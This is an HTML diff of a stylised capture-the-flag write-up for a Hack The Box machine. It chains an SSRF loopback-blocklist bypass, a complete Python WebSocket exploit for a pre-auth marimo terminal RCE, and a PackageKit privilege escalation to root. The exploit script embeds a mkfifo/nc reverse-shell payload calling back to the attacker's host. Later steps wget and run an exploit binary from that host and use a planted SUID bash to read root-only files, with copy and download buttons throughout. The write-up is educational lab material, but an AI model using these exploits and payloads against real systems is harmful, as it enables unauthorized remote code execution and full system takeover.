+          <label class="fxitem"><span>NEON GLOW</span><span class="row"><input type="checkbox" class="switch" id="fxGlow" checked><span>bloom</span></span></label>
+          <div class="fxitem"><span>PROFILE</span><button id="fxReset">↺ RESET FX</button></div>
+        </div>
+      </div>
+      <div class="scrollcue stage" style="--d:.72s">▼ SCROLL TO ENGAGE ▼</div>
+    </section>
+
+    <!-- ============ 0x00 ============ -->
+    <section class="phase rv" id="phase-00" style="--acc:var(--cyn)">
+      <div class="phead"><span class="hex">0x00</span><h2>WIRE UP</h2></div>
+      <div class="rule"><b>⌨ TERMINAL DISCIPLINE — the lesson of this box:</b> prompt <code>kali</code> = attack box (servers, git, exploit.py). Prompt <code>marimo@cohort</code> inside the nc listener = target (wget, exploit binary, flags). The exploit.py window is a <b>display</b>, not a shell. One line at a time in dumb shells. Never paste <code>&lt;PLACEHOLDERS&gt;</code> literally.</div>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">c1ph3r5t0rm@kali:~/HTB/cohort</span><span class="trole">ATTACK BOX</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">echo "10.129.244.174 cohort.htb nb-1be3782a8afd3ad5.cohort.htb" | sudo tee -a /etc/hosts</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">export TARGET=10.129.244.174</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">export LHOST=$(ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}')</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">echo $LHOST</span><button class="copy">COPY</button></div>
+          <div class="hint">→ 10.10.15.147 · tun0, never eth0 — every callback depends on it</div>
+        </div>
+      </div>
+      <div class="why rv"><h4>💡 WHY IT WORKS</h4><p>nginx routes by <code>Host</code>/SNI — both vhosts must resolve to the target before anything else. Exporting <code>TARGET</code>/<code>LHOST</code> once means no stale IPs and no literal-placeholder disasters later.</p></div>
+    </section>
+
+    <!-- ============ 0x01 ============ -->
+    <section class="phase rv" id="phase-01" style="--acc:var(--grn)">
+      <div class="phead"><span class="hex">0x01</span><h2>RECON</h2></div>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">c1ph3r5t0rm@kali — enumeration</span><span class="trole">ATTACK BOX</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">nmap -p- -sV -T3 -sC $TARGET</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">feroxbuster -u https://cohort.htb/ --insecure</span><button class="copy">COPY</button></div>
+          <pre class="out"><span class="dim">PORT   STATE SERVICE</span>
+22/tcp open  ssh · 80/tcp open http (→443) · 443/tcp open ssl/http nginx 1.24.0</pre>
+          <table class="findings">
+            <tr><th>PATH</th><th>STATUS</th><th>INTEL</th></tr>
+            <tr><td>/</td><td class="st s200">200</td><td>data-feed preview portal — the fetcher lives here</td></tr>
+            <tr><td>/api/</td><td class="st s301">301</td><td>insights-api surface</td></tr>
+            <tr><td>/assets/</td><td class="st s301">301</td><td>static noise</td></tr>
+            <tr><td>/status</td><td class="st s403">403</td><td>exists but external-denied → loopback-only jewel</td></tr>
+            <tr><td>/api/health</td><td class="st s200">200</td><td>liveness probe</td></tr>
+            <tr><td>[filtered]</td><td class="st s405">405</td><td>GET rejected → POST-only fetcher hint</td></tr>
+          </table>
+        </div>
+      </div>
+      <div class="why rv"><h4>💡 WHY IT WORKS</h4><p>Only 22/80/443 — web is the path; let the full-port scan grind in the background. The <code>403 /status</code> is the tell: it exists but denies <em>external</em> clients. The auto-filtered <code>405</code> hints at a POST-only endpoint — the feed fetcher. <code>--insecure</code> skips the self-signed cert.</p></div>
+    </section>
+
+    <!-- ============ 0x02 ============ -->
+    <section class="phase rv" id="phase-02" style="--acc:var(--amb)">
+      <div class="phead"><span class="hex">0x02</span><h2>SSRF → INTERNAL MAP</h2></div>
+      <p>The portal's <b>data-feed preview</b> form fetches any URL server-side and claims "internal and loopback addresses are rejected" — a naive string blocklist. Validate with a callback, then bypass.</p>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">callback catcher</span><span class="trole">ATTACK BOX</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">python3 -m http.server 6767</span><button class="copy">COPY</button></div>
+          <pre class="out">10.129.244.174 - - "GET /ping HTTP/1.1" 404 -   <span class="ok">← callback = SSRF confirmed (404 is fine)</span></pre>
+        </div>
+      </div>
+      <div class="term web rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">browser → https://cohort.htb · feed preview field</span><span class="trole">WEB FORM — NOT A SHELL</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">▸</span><span class="cmd">http://10.10.15.147:6767/ping</span><button class="copy">COPY</button></div>
+          <div class="hint">step 1 — prove the server fetches attacker URLs</div>
+          <div class="cmdline"><span class="prompt">▸</span><span class="cmd">http://127.1/status</span><button class="copy">COPY</button></div>
+          <div class="hint">step 2 — shortened loopback sails past the blocklist</div>
+        </div>
+      </div>
+      <div class="term target rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">cohort.htb — SSRF response loot</span><span class="trole">TARGET</span></div>
+        <div class="tbody">
+<pre class="out">{ <span class="key">"service"</span>:"cohort-edge", <span class="key">"status"</span>:"ok", <span class="key">"generated_by"</span>:"nginx",
+  <span class="key">"upstreams"</span>:[
+    {"name":"marketing","host":"cohort.htb","root":"/var/www/cohort"},
+    {"name":"insights-api","host":"cohort.htb","path":"/api/","target":"127.0.0.1:5000"},
+    <span class="ok">{"name":"notebooks","host":"nb-1be3782a8afd3ad5.cohort.htb","target":"127.0.0.1:8888",
+     "note":"internal analyst workspace, not for external use"}</span> ] }</pre>
+        </div>
+      </div>
+      <div class="gotcha rv"><h4>⚠ GOTCHA</h4><p><code>http://127.1/status</code> is a <b>payload for the web form</b> — typed into zsh it's just "no such file or directory". The <em>target</em> fetches it; that's the whole point of SSRF. Fallback ladder if filtered: <code>127.0.1</code>, <code>[::1]</code>, <code>2130706433</code>.</p></div>
+      <div class="why rv"><h4>💡 WHY IT WORKS</h4><p>The filter blocklists the literal string <code>127.0.0.1</code>, but <code>127.1</code> is valid shorthand for the same loopback address — the kernel expands it, the blocklist doesn't. Internally nginx allows loopback to <code>/status</code>, leaking the marimo vhost and its internal port map.</p></div>
+    </section>
+
+    <!-- ============ 0x03 ============ -->
+    <section class="phase rv" id="phase-03" style="--acc:var(--mag)">
+      <div class="phead"><span class="hex">0x03</span><h2>MARIMO PRE-AUTH RCE</h2><span class="cve">CVE-2026-39987</span></div>
+      <p>The notebooks vhost runs <b>marimo 0.20.4</b> (&lt; 0.23.0): <code>/terminal/ws</code> performs no auth validation — connect, get a PTY. nginx force-upgrades to TLS, so plain <code>ws://</code> PoCs die with <code>301 Refused WebSocket upgrade</code>. A manual <code>wss://</code> client is required.</p>
+      <div class="gotcha red rv"><h4>⚠ PORT SWAP + SHELL HYGIENE</h4><p>The callback server owns 6767 — <b>Ctrl+C it first</b>, then start the shell listener on the same port. And <b>skip the pty.spawn upgrade</b>: Ctrl+C under rlwrap kills nc and drops your session. The dumb shell is all this chain needs.</p></div>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">exploit.py — manual TLS + RFC6455 client</span><span class="trole">ATTACK BOX</span>
+          <span class="tbtns"><button class="copy" data-target="#exploitCode">COPY ALL</button><button class="copy" id="dlExploit">⬇ .PY</button></span></div>
+        <div class="tbody">
+<pre class="code" id="exploitCode">import socket, ssl, base64, os, struct, sys, time
+
+HOST  = "nb-1be3782a8afd3ad5.cohort.htb"
+IP    = sys.argv[1] if len(sys.argv) &gt; 1 else "10.129.244.174"
+LHOST = os.environ.get("LHOST") or sys.exit("[-] export LHOST first")
+PORT  = 443
+
+raw = socket.create_connection((IP, PORT), timeout=10)
+ctx = ssl.create_default_context()
+ctx.check_hostname = False
+ctx.verify_mode = ssl.CERT_NONE
+s = ctx.wrap_socket(raw, server_hostname=HOST)
+
+key = base64.b64encode(os.urandom(16)).decode()
+req = (f"GET /terminal/ws HTTP/1.1\r\nHost: {HOST}\r\nUpgrade: websocket\r\n"
+       f"Connection: Upgrade\r\nSec-WebSocket-Key: {key}\r\n"
+       f"Sec-WebSocket-Version: 13\r\nOrigin: https://{HOST}\r\n\r\n")
+s.sendall(req.encode())
+resp = s.recv(4096)
+print(resp.decode(errors="ignore"))
+if b"101" not in resp: sys.exit("[-] WebSocket upgrade failed")
+print("[+] WebSocket connected")
+
+def ws_send(sock, data):
+    payload = data.encode(); mask = os.urandom(4)
+    masked = bytes(b ^ mask[i % 4] for i, b in enumerate(payload))
+    n = len(payload)
+    if n &lt; 126:     header = struct.pack("!BB", 0x81, 0x80 | n)
+    elif n &lt; 65536: header = struct.pack("!BBH", 0x81, 0x80 | 126, n)
+    else:           header = struct.pack("!BBQ", 0x81, 0x80 | 127, n)
+    sock.sendall(header + mask + masked)
+
+def ws_recv(sock):
+    hdr = sock.recv(2)
+    if len(hdr) &lt; 2: return None
+    ln = hdr[1] &amp; 0x7F
+    if ln == 126:   ln = struct.unpack("!H", sock.recv(2))[0]
+    elif ln == 127: ln = struct.unpack("!Q", sock.recv(8))[0]
+    data = b""
+    while len(data) &lt; ln:
+        chunk = sock.recv(ln - len(data))
+        if not chunk: break
+        data += chunk
+    return data.decode(errors="ignore")
+
+time.sleep(1)
+try:
+    while True:
+        banner = ws_recv(s)
+        if not banner: break
+        print(banner, end="")
+        if "$" in banner or "#" in banner: break
+except Exception: pass
+
+payload = f"id; rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc {LHOST} 6767 &gt;/tmp/f; hostname\n"
+ws_send(s, payload)
+print("[+] Reverse shell payload sent — check your listener")
+try:
+    while True:
+        data = ws_recv(s)
+        if not data: break
+        print(data, end="")
+except Exception: pass</pre>
+        </div>
+      </div>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">terminal A — listener</span><span class="trole">ATTACK BOX</span></div>
+        <div class="tbody"><div class="cmdline"><span class="prompt">$</span><span class="cmd">rlwrap nc -lvnp 6767</span><button class="copy">COPY</button></div></div>
+      </div>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">terminal B — fire</span><span class="trole">ATTACK BOX</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">python3 exploit.py $TARGET</span><button class="copy">COPY</button></div>
+<pre class="out">HTTP/1.1 <span class="ok">101 Switching Protocols</span>
+Upgrade: websocket
+<span class="ok">[+] WebSocket connected</span>
+[+] Reverse shell payload sent — check your listener</pre>
+        </div>
+      </div>
+      <div class="term target rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">marimo@cohort — inside terminal A only</span><span class="trole">TARGET</span></div>
+        <div class="tbody">
+<pre class="out">connect to [10.10.15.147] from (UNKNOWN) [10.129.244.174]
+uid=1000(marimo) gid=1000(marimo) groups=1000(marimo)</pre>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">cat ~/user.txt</span><button class="copy">COPY</button></div>
+<pre class="out"><span class="lock">🔒</span> <span class="flag" title="Redacted for public release" aria-label="flag redacted">████████████████████████████████</span>   <span class="ok">← FLAG #1 ✅</span></pre>
+        </div>
+      </div>
+      <div class="why rv"><h4>💡 WHY IT WORKS</h4><p>The script wraps the socket in TLS (satisfying nginx's forced upgrade), performs the RFC6455 handshake, and speaks masked WebSocket frames straight into the unauthenticated <code>/terminal/ws</code> PTY. The mkfifo pipeline pipes an interactive <code>sh</code> back to the listener.</p></div>
+    </section>
+
+    <!-- ============ 0x04 ============ -->
+    <section class="phase rv" id="phase-04" style="--acc:var(--red)">
+      <div class="phead"><span class="hex">0x04</span><h2>PACK2THEROOT</h2><span class="cve">CVE-2026-41651</span></div>
+      <div class="term target rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">marimo@cohort — confirm ON TARGET</span><span class="trole">TARGET</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">dpkg-query -W packagekit</span><button class="copy">COPY</button></div>
+<pre class="out">packagekit    <span class="warn">1.2.8-2ubuntu1.2</span>    ← inside vulnerable 1.0.2–1.3.4 (fixed 1.3.5)</pre>
+        </div>
+      </div>
+      <div class="gotcha rv"><h4>⚠ GOTCHA</h4><p>Run this <b>on cohort</b> — on Kali it returns Kali's own patched <code>1.3.5-1</code> libs, a red herring. And serve the PoC from <b>inside</b> the repo dir, or the wget 404s.</p></div>
+      <div class="term kali rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">new tab — keep 6767 alive!</span><span class="trole">ATTACK BOX</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">git clone https://github.com/Vozec/CVE-2026-41651</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">cd CVE-2026-41651</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">python3 -m http.server 9191</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">curl -sI http://127.0.0.1:9191/cve-2026-41651</span><button class="copy">COPY</button></div>
+          <div class="hint">verify 200 OK before blaming the target · repo ships a prebuilt ELF (Ubuntu 24.04 / Debian 12 tested)</div>
+        </div>
+      </div>
+      <div class="term target rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">marimo@cohort:/tmp — nc window ONLY</span><span class="trole">TARGET</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">cd /tmp</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">wget http://10.10.15.147:9191/cve-2026-41651</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">chmod +x cve-2026-41651</span><button class="copy">COPY</button></div>
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">./cve-2026-41651</span><button class="copy">COPY</button></div>
+<pre class="out">[*] Building packages (pure C)...
+[+] dummy   : /tmp/.pk-dummy-XX.deb
+[+] payload : /tmp/.pk-payload-XX.deb
+[*] Step 1 : InstallFiles(SIMULATE=0x4, dummy) [async]
+[*] Step 2 : InstallFiles(NONE=0x0, payload) [async]
+<span class="err">[!] PK error 48: Failed to obtain authentication.</span>   <span class="warn">← EXPECTED, harmless</span>
+[+] t+1s: payload-exists dpkg_lock-free suid=FOUND
+uid=1000(marimo) gid=1000(marimo) <span class="ok">euid=0(root)</span> groups=1000(marimo)
+<span class="ok">[+] SUCCESS — SUID bash at t+0ms</span></pre>
+        </div>
+      </div>
+      <div class="why rv"><h4>💡 WHY IT WORKS</h4><p>Three chained bugs in <code>pk-transaction.c</code>: <b>SIMULATE (0x4) skips polkit</b> → state hits READY and queues the dispatch idle. The second async <code>InstallFiles</code> <b>unconditionally overwrites</b> cached flags/paths, but the backward state transition is <b>silently rejected</b> — so at dispatch, the late flag read picks up the attacker's values and dpkg installs the payload <b>as root</b>. Both D-Bus calls are fire-and-forget before the idle fires: no race to win. <code>postinst</code> drops SUID bash at <code>/tmp/.suid_bash</code>.</p></div>
+    </section>
+
+    <!-- ============ 0x05 ============ -->
+    <section class="phase rv" id="phase-05" style="--acc:var(--gold)">
+      <div class="phead"><span class="hex">0x05</span><h2>ROOT ONE-SHOT</h2></div>
+      <div class="gotcha red rv"><h4>⚠ THE FINAL BOSS: HANGUP</h4><p>The exploit execs an <b>interactive</b> <code>bash -p</code> at the end — in a dumb mkfifo shell with no TTY it dies instantly: <code>Hangup</code> + <code>Cannot set tty process group</code> spam, connection closed before you can cat anything. <b>Don't go interactive.</b> The SUID bash is already on disk — re-pop a shell and make it run one command and exit.</p></div>
+      <div class="term target rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">marimo@cohort — fresh nc shell, ONE line</span><span class="trole">TARGET</span></div>
+        <div class="tbody">
+          <div class="cmdline"><span class="prompt">$</span><span class="cmd">/tmp/.suid_bash -p -c 'id; cat /root/root.txt'</span><button class="copy">COPY</button></div>
+<pre class="out">uid=1000(marimo) gid=1000(marimo) <span class="ok">euid=0(root)</span> groups=1000(marimo)
+<span class="lock">🔒</span> <span class="flag" title="Redacted for public release" aria-label="flag redacted">████████████████████████████████</span>   <span class="ok">← FLAG #2 ✅</span></pre>
+        </div>
+      </div>
+      <div class="why rv"><h4>💡 WHY IT WORKS</h4><p><code>-p</code> preserves euid=0 (without it bash drops privileges); <code>-c</code> runs the string <b>non-interactively</b> and exits — no TTY, no job control, no Hangup. The flag prints straight into the listener. Both flags submitted → <b>585 XP</b>.</p></div>
+    </section>
+
+    <!-- ============ DEBUG ============ -->
+    <section class="sect rv" id="debug">
+      <h2>🐞 DEBUG LOG — EVERY ERROR, DECODED</h2>
+      <div class="sub">the honest record: seven failures from the live run, each with its fix</div>
+      <div class="dgrid">
+        <div class="dcard rv"><span class="eid">E1</span><span class="derr">zsh: no such file or directory: http://127.1/status</span><span class="dfix"><b>FIX:</b> SSRF payload belongs in the <b>web form</b>, not the shell. The target fetches it — your box never touches 127.1.</span></div>
+        <div class="dcard rv" style="--d:.06s"><span class="eid">E2</span><span class="derr">zsh: no such file or directory: LHOST</span><span class="dfix"><b>FIX:</b> <code>&lt;LHOST&gt;</code> was a placeholder — <code>&lt;</code> is shell input redirection. Substitute the real tun0 IP: <code>10.10.15.147</code>.</span></div>
+        <div class="dcard rv" style="--d:.12s"><span class="eid">E3</span><span class="derr">cat: /home/smey/user.txt: No such file or directory</span><span class="dfix"><b>FIX:</b> target command pasted at a <b>Kali</b> prompt. The flag lives on cohort — only the nc window is the target.</span></div>
+        <div class="dcard rv" style="--d:.18s"><span class="eid">E4</span><span class="derr">dpkg showed packagekit 1.3.5-1 (patched?!)</span><span class="dfix"><b>FIX:</b> that was <b>Kali's own libs</b>. On target: <code>1.2.8-2ubuntu1.2</code> → vulnerable. Read the prompt before trusting output.</span></div>
+        <div class="dcard rv" style="--d:.24s"><span class="eid">E5</span><span class="derr">wget 404 / chmod: cannot access 'cve-2026-41651'</span><span class="dfix"><b>FIX:</b> http.server was rooted at the <b>parent</b> dir — the binary lived one level deeper. <code>cd</code> into the repo, restart, verify with <code>curl -sI</code>.</span></div>
+        <div class="dcard rv" style="--d:.3s"><span class="eid">E6</span><span class="derr">sh: 1: cd: can't cd to /home/marimo/HTB/Cohort/CVE-2026-41651</span><span class="dfix"><b>FIX:</b> Kali-side commands pasted into the <b>target</b> shell. Kali serves, target wgets — never the reverse.</span></div>
+        <div class="dcard rv" style="--d:.36s"><span class="eid">E7</span><span class="derr">Hangup / Cannot set tty process group (Inappropriate ioctl for device)</span><span class="dfix"><b>FIX:</b> interactive <code>bash -p</code> (and <code>pty.spawn</code> + Ctrl+C) dies in the dumb fifo shell. Skip upgrades; use <code>/tmp/.suid_bash -p -c '…'</code> one-shot.</span></div>
+      </div>
+    </section>
+
+    <!-- ============ OPSEC ============ -->
+    <section class="sect rv" id="opsec">
+      <h2>🧹 OPSEC GOTCHAS</h2>
+      <div class="sub">leave the box cleaner than you found it</div>
+      <ul class="oplist">
+        <li class="rv"><b>CLEANUP:</b> <code>rm -f /tmp/f /tmp/.pk-*.deb /tmp/cve-2026-41651</code> and strip the SUID bit after claiming root.</li>
+        <li class="rv"><b>EXPECTED NOISE:</b> <code>PK error 48</code> and a packagekitd SIGABRT are side-effects, not failures — the SUID bash is already on disk and the daemon re-activates via D-Bus.</li>
+        <li class="rv"><b>STALE INTEL:</b> never reuse another writeup's IPs. This run: target <code>10.129.244.174</code>, attack <code>10.10.15.147</code> — yours will differ.</li>
+        <li class="rv"><b>DISCLOSURE:</b> flags stay redacted in public artifacts. Publish the method, never the loot.</li>
+        <li class="rv"><b>SCOPE:</b> performed against an authorized Hack The Box lab instance. Reproduce only where you have permission.</li>
+      </ul>
+      <div class="term target rv">
+        <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">marimo@cohort — post-root hygiene</span><span class="trole">TARGET</span></div>
+        <div class="tbody"><div class="cmdline"><span class="prompt">#</span><span class="cmd">rm -f /tmp/f /tmp/.pk-*.deb /tmp/cve-2026-41651</span><button class="copy">COPY</button></div></div>
+      </div>
+    </section>
+
+    <!-- ============ TAKEAWAYS ============ -->
+    <section class="sect rv" id="takeaways">
+      <h2>📌 TAKEAWAYS</h2>
+      <div class="sub">what this box actually teaches</div>
+      <ol class="takes">
+        <li class="rv"><b>The prompt is ground truth.</b> Every "exploit failure" on this box was a wrong-terminal paste. Read the prompt before every paste.</li>
+        <li class="rv"><b>Non-interactive beats interactive</b> on fragile shells: <code>-p -c 'id; cat …'</code> turns a Hangup-prone root shell into a clean one-shot.</li>
+        <li class="rv">Naive string blocklists die to <b>shortened loopback</b> (<code>127.1</code>) — always keep a bypass ladder ready.</li>
+        <li class="rv">Forced <code>wss://</code> upgrades break stock PoCs — a 60-line manual TLS/WebSocket client is a core skill.</li>
+        <li class="rv">Pack2TheRoot is a <b>deterministic</b> TOCTOU: SIMULATE skips polkit, silent state rejection keeps READY, the late flag read seals it. Expected errors ≠ failure.</li>
+        <li class="rv">Verify your file-server root with <code>curl -sI</code> <b>before</b> blaming the target.</li>
+      </ol>
+    </section>
+  </main>
+</div>
+
+<footer>
+  <pre class="gg" aria-hidden="true">
+  ██████╗  ██████╗
+ ██╔════╝ ██╔════╝
+ ██║  ███╗██║  ███╗
+ ██║   ██║██║   ██║
+ ╚██████╔╝╚██████╔╝
+  ╚═════╝  ╚═════╝</pre>
+  <div class="sig">COHORT.HTB → ROOT // 585 XP BANKED</div>
+  <div class="aff">WRITEUP BY C1PH3R5T0RM · AFFILIATED WITH SudoC4T</div>
+  <div class="aff" style="color:var(--dim)">STAY STEALTHY. STAY CURIOUS. 🏴</div>
+  <p class="disc">Educational writeup performed on an authorized Hack The Box laboratory instance. All flags are redacted. Techniques are documented for defenders and students — reproduce only in environments where you have explicit permission.</p>
+</footer>
+
+<button id="toTop" aria-label="back to top">▲</button>
+
+<script>
+(function(){
+'use strict';
+var doc = document, body = doc.body;
+var reduced = window.matchMedia && window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+/* ---------- matrix rain ---------- */
+var canvas = doc.getElementById('rain'), ctx = canvas.getContext('2d');
+var CHARS = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@#$%^&*()[]=+;:';
+var rain = { on:true, speed:1, density:1, drops:[], cell:16, w:0, h:0, raf:0, last:0, running:false };
+function rainSize(){
+  var dpr = Math.min(window.devicePixelRatio || 1, 1.5);
+  rain.w = window.innerWidth; rain.h = window.innerHeight;
+  canvas.width = Math.floor(rain.w * dpr); canvas.height = Math.floor(rain.h * dpr);
+  ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+  rain.cell = Math.max(9, Math.round(16 / rain.density));
+  var cols = Math.ceil(rain.w / rain.cell);
+  rain.drops = [];
+  for (var i = 0; i < cols; i++) rain.drops.push(Math.random() * -40);
+  ctx.fillStyle = '#030805'; ctx.fillRect(0, 0, rain.w, rain.h);
+}
+function rainStep(ts){
+  if (!rain.running) return;
+  rain.raf = window.requestAnimationFrame(rainStep);
+  var interval = 52 / rain.speed;
+  if (ts - rain.last < interval) return;
+  rain.last = ts;
+  ctx.fillStyle = 'rgba(3,8,5,0.09)'; ctx.fillRect(0, 0, rain.w, rain.h);
+  ctx.font = (rain.cell - 2) + 'px monospace';
+  for (var i = 0; i < rain.drops.length; i++){
+    var ch = CHARS.charAt(Math.floor(Math.random() * CHARS.length));
+    var y = rain.drops[i] * rain.cell;
+    ctx.fillStyle = Math.random() < 0.07 ? '#00e5ff' : '#00ff66';
+    ctx.fillText(ch, i * rain.cell, y);
+    if (y > rain.h && Math.random() > 0.972) rain.drops[i] = 0;
+    rain.drops[i]++;
+  }
+}
+function rainStart(){
+  if (rain.running || !rain.on || reduced) return;
+  rain.running = true; rain.last = 0;
+  rain.raf = window.requestAnimationFrame(rainStep);
+}
+function rainStop(){
+  rain.running = false;
+  if (rain.raf) window.cancelAnimationFrame(rain.raf);
+  rain.raf = 0;
+}
+rainSize();
+if (!reduced) rainStart();
+doc.addEventListener('visibilitychange', function(){
+  if (doc.hidden) rainStop(); else rainStart();
+});
+var rzT = 0;
+window.addEventListener('resize', function(){
+  window.clearTimeout(rzT);
+  rzT = window.setTimeout(function(){ rainSize(); }, 160);
+});
+
+/* ---------- FX console ---------- */
+var fx = { rain:true, speed:1, density:1, scan:true, flick:true, glow:true };
+try {
+  var saved = window.localStorage.getItem('cohortFX');
+  if (saved){
+    var p = JSON.parse(saved);
+    if (p && typeof p === 'object'){
+      fx.rain = p.rain !== false; fx.scan = p.scan !== false;
+      fx.flick = p.flick !== false; fx.glow = p.glow !== false;
+      var sp = parseFloat(p.speed), de = parseFloat(p.density);
+      if (isFinite(sp)) fx.speed = Math.min(2.4, Math.max(0.4, sp));
+      if (isFinite(de)) fx.density = Math.min(1.8, Math.max(0.5, de));
+    }
+  }
+} catch(e){}
+var elRain = doc.getElementById('fxRain'), elSpeed = doc.getElementById('fxSpeed'),
+    elDensity = doc.getElementById('fxDensity'), elScan = doc.getElementById('fxScan'),
+    elFlick = doc.getElementById('fxFlick'), elGlow = doc.getElementById('fxGlow'),
+    elSpeedVal = doc.getElementById('fxSpeedVal'), elDensityVal = doc.getElementById('fxDensityVal');
+function fxApply(){
+  body.setAttribute('data-scan', fx.scan ? '1' : '0');
+  body.setAttribute('data-flick', fx.flick ? '1' : '0');
+  body.setAttribute('data-glow', fx.glow ? '1' : '0');
+  rain.on = fx.rain; rain.speed = fx.speed;
+  canvas.style.display = fx.rain ? 'block' : 'none';
+  if (fx.rain) { rainStart(); } else { rainStop(); }
+  if (rain.density !== fx.density){ rain.density = fx.density; rainSize(); }
+  elRain.checked = fx.rain; elScan.checked = fx.scan; elFlick.checked = fx.flick; elGlow.checked = fx.glow;
+  elSpeed.value = String(fx.speed); elDensity.value = String(fx.density);
+  elSpeedVal.textContent = fx.speed.toFixed(1) + '\u00d7';
+  elDensityVal.textContent = fx.density.toFixed(1) + '\u00d7';
+  try { window.localStorage.setItem('cohortFX', JSON.stringify(fx)); } catch(e){}
+}
+elRain.addEventListener('change', function(){ fx.rain = elRain.checked; fxApply(); });
+elScan.addEventListener('change', function(){ fx.scan = elScan.checked; fxApply(); });
+elFlick.addEventListener('change', function(){ fx.flick = elFlick.checked; fxApply(); });
+elGlow.addEventListener('change', function(){ fx.glow = elGlow.checked; fxApply(); });
+elSpeed.addEventListener('input', function(){ fx.speed = parseFloat(elSpeed.value); fxApply(); });
+elDensity.addEventListener('input', function(){ fx.density = parseFloat(elDensity.value); fxApply(); });
+doc.getElementById('fxReset').addEventListener('click', function(){
+  fx = { rain:true, speed:1, density:1, scan:true, flick:true, glow:true };
+  fxApply();
+});
+fxApply();
+
+/* ---------- typewriter ---------- */
+var typeEl = doc.getElementById('typeTarget');
+var PHRASES = [
+  'C1PH3R5T0RM // SudoC4T // SSRF \u2192 WS RCE \u2192 TOCTOU \u2192 ROOT',
+  'COHORT.HTB :: ROOTED :: 585 XP BANKED',
+  'CVE-2026-39987 + CVE-2026-41651 :: CHAINED'
+];
+if (!reduced && typeEl){
+  var pi = 0, ci = 0, deleting = false;
+  typeEl.textContent = '';
+  var typeTick = function(){
+    var phrase = PHRASES[pi];
+    if (!deleting){
+      ci++;
+      typeEl.textContent = phrase.slice(0, ci);
+      if (ci === phrase.length){ deleting = true; window.setTimeout(typeTick, 2400); return; }
+      window.setTimeout(typeTick, 34);
+    } else {
+      ci--;
+      typeEl.textContent = phrase.slice(0, ci);
+      if (ci === 0){ deleting = false; pi = (pi + 1) % PHRASES.length; window.setTimeout(typeTick, 500); return; }
+      window.setTimeout(typeTick, 16);
+    }
+  };
+  window.setTimeout(typeTick, 900);
+}
+
+/* ---------- copy + downloads ---------- */
+function copyText(t){
+  if (navigator.clipboard && window.isSecureContext){
+    return navigator.clipboard.writeText(t);
+  }
+  return new Promise(function(res, rej){
+    var ta = doc.createElement('textarea');
+    ta.value = t; ta.setAttribute('readonly','');
+    ta.style.position = 'fixed'; ta.style.opacity = '0';
+    body.appendChild(ta); ta.select();
+    try { doc.execCommand('copy') ? res() : rej(new Error('copy')); }
+    catch(e){ rej(e); }
+    finally { body.removeChild(ta); }
+  });
+}
+function flash(btn, ok, label){
+  var orig = btn.innerHTML;
+  btn.textContent = ok ? (label || 'COPIED \u2713') : 'FAILED \u2717';
+  btn.classList.add(ok ? 'ok' : 'err');
+  window.setTimeout(function(){
+    btn.innerHTML = orig; btn.classList.remove('ok','err');
+  }, 1400);
+}
+var copyBtns = doc.querySelectorAll('.copy');
+for (var b = 0; b < copyBtns.length; b++){
+  (function(btn){
+    if (btn.id === 'dlExploit') return;
+    btn.addEventListener('click', function(){
+      var targetSel = btn.getAttribute('data-target');
+      var src = targetSel ? doc.querySelector(targetSel) : btn.parentElement.querySelector('.cmd');
+      if (!src) return;
+      copyText(src.innerText).then(function(){ flash(btn, true); }, function(){ flash(btn, false); });
+    });
+  })(copyBtns[b]);
+}
+function download(name, text, mime){
+  var blob = new Blob([text], { type: mime });
+  var url = URL.createObjectURL(blob);
